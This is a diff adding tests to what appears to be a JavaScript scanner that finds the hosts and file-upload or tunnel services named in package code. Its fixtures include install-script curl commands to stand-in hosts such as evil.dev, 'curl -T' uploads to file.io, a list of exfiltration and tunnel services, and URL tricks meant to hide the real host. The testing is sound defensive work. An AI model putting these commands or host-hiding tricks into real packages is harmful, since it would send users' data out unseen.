@@ -18,6 +18,13 @@ test('a script names the hosts of the URLs in its strings, each with the line it
     { 'api.stripe.com': 1, 'stream.example.io': 2, 'cdn.jsdelivr.net': 3 }, 'any case, in any quote, a template\'s too')
   assert.deepEqual(hosts('lib/a.js', 'get("http://45.12.3.9:8080/p")\nget("https://user:pw@evil.co/x")\nget("ftp://files.host.net/x")\nget("https://EVIL.co/again")\n'),
     { '45.12.3.9': 1, 'evil.co': 2, 'files.host.net': 3 }, 'an address, a user\'s name and port aside; each host once')
+  assert.deepEqual(['me', 'evil.dev\\\\.'].map(user => 'github.com' in hosts('lib/a.js', `get("https://${user}@github.com/org/repo/issues")\n`)), [true, false], 'GitHub\'s own only where a request goes to it')
+  assert.deepEqual(hosts('lib/a.js', 'get("https://one.dev?to=me@nodejs.org")\nget("https://two.dev#@nodejs.org")\nget("https://three.dev\\\\@nodejs.org/x")\nget("https://a\\x65@four.dev?at=@nodejs.org")\n'),
+    { 'one.dev': 1, 'two.dev': 2, 'three.dev': 3, 'four.dev': 4 }, 'the one a request goes to, whatever its query, fragment or path holds')
+  assert.deepEqual(hosts('lib/a.js', 'get("https://github.com/org/repo/pull/%zz%2Epatch")\n'), { 'github.com/org/repo': 1 }, 'an escape in GitHub\'s read beside a malformed one, as no page may be there')
+  assert.deepEqual(hosts('lib/a.js', 'get("https://github.com/用户名/仓库名")\nget("https://github.com/caf%C3%A9/b%zz")\n'), { 'github.com/用户名/仓库名': 1, 'github.com/café/b%zz': 2 }, 'its names as written, not as a URL escapes them')
+  const install = 'curl "https://${USER?}:x@evil.dev/a"; curl https://${USER#x}@two.dev/b; curl https://${USER:?}@github.com/org/repo/x.tgz; curl https://${USER?${ID}}@github.com/org/other/x.tgz'
+  assert.deepEqual(hosts('package.json', JSON.stringify({ scripts: { install } })), { 'evil.dev': 1, 'two.dev': 1, 'github.com/org/repo': 1, 'github.com/org/other': 1 }, 'after a user a shell puts in, whatever its `${…}` holds')
   assert.deepEqual(hosts('bin/cli', '#!/usr/bin/env node\nget("https://registry.example.dev/x")\n'), { 'registry.example.dev': 2 }, 'a script node runs by its hashbang')
   assert.deepEqual(hosts('bin/cli', '\uFEFF#!/usr/bin/env node\nget("https://registry.example.dev/x")\n'), { 'registry.example.dev': 2 }, 'a byte order mark before it')
   assert.deepEqual(hosts('lib/a.js', 'if (/^https:\\/\\/api\\.evil\\.co\\//.test(url)) send(url)\nif (/^https?:\\/\\/other\\.co/.test(url)) send(url)\n'),
@@ -25,6 +32,8 @@ test('a script names the hosts of the URLs in its strings, each with the line it
   assert.deepEqual(hosts('lib/a.js', 'fetch("https:\\/\\/api.evil.com\\/x")\n'), { 'api.evil.com': 1 }, 'a string\'s, its slashes escaped as JSON can write them')
   assert.deepEqual(hosts('lib/a.js', 'get("https://пример.рф/x")\nget("https://api.evil.com.рф/x")\nget("https://xn--e1afmkfd.xn--p1ai/x")\n'),
     { 'пример.рф': 1, 'api.evil.com.рф': 2, 'xn--e1afmkfd.xn--p1ai': 3 }, 'an internationalized name, whole, as written or as punycode')
+  assert.deepEqual(hosts('lib/a.js', `const t = \`https:\\/\\/first.dev\n${'\\.\\.\\.\n'.repeat(50)}\${x}\nhttps:\\/\\/evil\\.dev/x\nhttps://third.dev\``),
+    { 'first.dev': 1, 'evil.dev': 53, 'third.dev': 54 }, 'on its own line of a template, past what lines before it escape')
 })
 
 test('a host named in a comment, built as the code runs, local, reserved or a namespace, is none', () => {
@@ -73,15 +82,39 @@ test('request catchers and out-of-band hosts, services that could be fine, and I
     ['Remote', ['paste-ee', 'transfer-sh', 'file-io', '0x0', 'ngrok', 'localtunnel', 'cloudflare-tunnel', 'serveo', 'pipedream-api']],
     ['IP lookup', ['ipify', 'ifconfig-me', 'icanhazip', 'ip-api', 'ipapi', 'checkip']],
   ], 'Pipedream\'s endpoints catch what is sent; its own API could be fine')
-  assert.deepEqual(exfiltration('lib/u.js', 'up("https://me@transfer.sh/x")\nup("https://file.io:443/x")\nup("//transfer.sh/y")\ncurl -T f https://file.io\nhttps://transfer.sh/z\n'),
-    { 'transfer-sh': [1, 3, 5], 'file-io': [2, 4] }, 'the host after a user, or before a port, of a URL without a scheme, or after a blank or the text\'s start')
-  for (const lookalike of ['scripts/transfer.sh', 'run("./transfer.sh")', 'this.file.io = io', 'up("https://transfer.sh@example.com/upload")', 'up("https://file.io:x@example.com")',
+  assert.deepEqual(exfiltration('lib/u.js', 'up("https://me@transfer.sh/x")\nup("https://file.io:443/x")\nup("//transfer.sh/y")\ncurl -T f https://file.io\nhttps://transfer.sh/z\nup("https://file.io:443?to=me@example.com")\n'),
+    { 'transfer-sh': [1, 3, 5], 'file-io': [2, 4, 6] }, 'the host after a user, or before a port, of a URL without a scheme, or after a blank or the text\'s start')
+  assert.deepEqual(exfiltration('lib/u.js', 'up(`https://${opts?.user}:${opts?.pass}@transfer.sh/x`)\nup(`https://${this.#key}@file.io/`)\ncurl "https://${USER?}:x@transfer.sh/"\n'),
+    { 'transfer-sh': [1, 3], 'file-io': [2] }, 'after a user of code put in it, whose `?` and `#` are none of the URL\'s')
+  for (const lookalike of ['up(`https://file.io:${opts?.pass}@example.com`)', 'up(`https://example.com${path}?to=me@transfer.sh`)', 'scripts/transfer.sh', 'run("./transfer.sh")', 'this.file.io = io', 'up("https://transfer.sh@example.com/upload")', 'up("https://file.io:x@example.com")', 'up("https://example.com?to=me@transfer.sh")',
     'get("https://example.com/assets//transfer.sh/readme")', 'get("https:\\/\\/example.com\\/a\\/\\/file.io")', '//transfer.sh for uploads',
     'get("https://example.com/path://transfer.sh/readme")', 'get("https://example.com/xhttps://file.io")', 'get("https://example.com/http://transfer.sh/readme")',
     'get("https:\\/\\/example.com\\/https:\\/\\/file.io")', 'go("https://ngrok.com/docs")', 'go("https://notpaste.ee")',
     'go("https://ipify.organic")', 'go("https://myipapi.co")', 'go("https://ngrok.io.evil.example/x")']) {
     assert.equal(exfiltration('lib/z.js', lookalike), null, lookalike)
   }
+})
+
+test('a URL of millions of characters read whole or passed over, and one repeated in one string read in time as its length: the host after them told', { timeout: 60_000 }, () => {
+  const han = '中文'.repeat(45e5)
+  for (const url of [`https://${han}@host.dev`, `https://${han}`, `https://${'ф.'.repeat(45e5)}`, `https://github.com/org/repo/issues/${han}`, `https://file.io:${han}`, 'https://github.com/org/repo/'.repeat(5e4)]) {
+    assert.equal(hosts('lib/a.js', `get("${url}")\nget("https://evil.dev/x")\n`)['evil.dev'], 2, url.slice(0, 40))
+    assert.deepEqual(exfiltration('lib/a.js', `get("${url}")\nget("https://transfer.sh/x")\n`)['transfer-sh'], [2], url.slice(0, 40))
+  }
+  assert.deepEqual(hosts('lib/a.js', `get("https://${'u'.repeat(1e4)}@host.dev")\nget("https://github.com/org/repo/issues/${'x'.repeat(1e4)}.patch")\n`), { 'host.dev': 1, 'github.com/org/repo': 2 },
+    'one of GitHub\'s too long to be read to its end named by its repository, as it may be no page')
+})
+
+test('a text read for the services it names in time as its length, whatever repeats in it', { timeout: 10_000 }, () => {
+  for (const text of ['file.io.', 'transfer.sh.', '//a.file.io.', "'//a@", "'//file.io@"].map(repeated => repeated.repeat(1e5))
+    .concat(`"//${'a'.repeat(1e7)}`, `"//${'фа'.repeat(5e6)}`, `"//${'a.'.repeat(5e6)}`)) {
+    assert.deepEqual(exfiltration('lib/a.js', `${text}\nup("https://transfer.sh/x"); up("https://me@a.b.file.io/x")\n`), { 'transfer-sh': [2], 'file-io': [2] }, text.slice(0, 20))
+  }
+  assert.deepEqual(exfiltration('lib/a.js', `up("https://${'a:b'.repeat(5000)}@${'c.'.repeat(50)}transfer.sh/x")`), { 'transfer-sh': [1] }, 'a user and a name as long as may be')
+  assert.deepEqual(exfiltration('lib/a.js', `\n${'"//file.io'.repeat(1e6)}`), { 'file-io': [2] }, 'one line that names one a million times')
+  const started = performance.now()
+  assert.equal(exfiltration('lib/a.js', `up("https://${'+'.repeat(1e7)}")`), null)
+  assert.ok(performance.now() - started < 10_000, 'a user of any character, none of them looked back from but a `?` or `#`')
 })
 
 test('a tag\'s level: red, orange or yellow, a level higher where a service under it is new to the file, never past red', () => {
